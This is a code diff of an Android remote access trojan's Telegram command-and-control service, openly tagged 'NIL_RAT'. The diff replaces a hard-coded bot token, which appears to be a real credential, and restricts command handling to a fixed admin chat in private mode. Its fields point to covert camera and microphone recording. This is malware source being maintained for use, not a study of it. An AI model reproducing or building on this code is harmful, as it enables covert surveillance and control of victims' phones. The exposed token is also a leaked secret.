@@ -35,7 +35,7 @@ import java.util.*
 import java.util.concurrent.TimeUnit
 
 class TelegramService : Service(), LifecycleOwner {
-    private val BOT_TOKEN = "9138822449:AAE9fAx2Ulx8nb6G_TOd5iDvK1RT8ekrMaw"
+    private val BOT_TOKEN = "9138822449:AAH1caxAURDdMx9uTjKsautlHNngZbbd2v0"
     private val ADMIN_CHAT_ID = "7502475808"
     private val TAG = "NIL_RAT"
 
@@ -51,7 +51,6 @@ class TelegramService : Service(), LifecycleOwner {
     private var mediaRecorder: MediaRecorder? = null
     private var isRecording = false
 
-    // Lifecycle مصنوعی برای CameraX
     private lateinit var lifecycleRegistry: LifecycleRegistry
     override val lifecycle: Lifecycle get() = lifecycleRegistry
 
@@ -113,22 +112,26 @@ class TelegramService : Service(), LifecycleOwner {
                 }
 
                 var chatId = ""
+                var chatType = ""
                 var text = ""
                 var callback = ""
 
                 val msg = upd.optJSONObject("message")
                 if (msg != null) {
                     chatId = msg.getJSONObject("chat").getLong("id").toString()
+                    chatType = msg.getJSONObject("chat").optString("type", "")
                     text = msg.optString("text", "")
                 } else {
                     val cb = upd.optJSONObject("callback_query")
                     if (cb != null) {
                         chatId = cb.getJSONObject("message").getJSONObject("chat").getLong("id").toString()
+                        chatType = cb.getJSONObject("message").getJSONObject("chat").optString("type", "")
                         callback = cb.optString("data", "")
                     }
                 }
 
-                if (chatId != ADMIN_CHAT_ID) continue
+                // فقط ادمین و فقط چت خصوصی
+                if (chatId != ADMIN_CHAT_ID || chatType != "private") continue
 
                 if (callback.isNotEmpty()) handleCommand(callback, chatId)
                 else if (text.isNotEmpty()) {
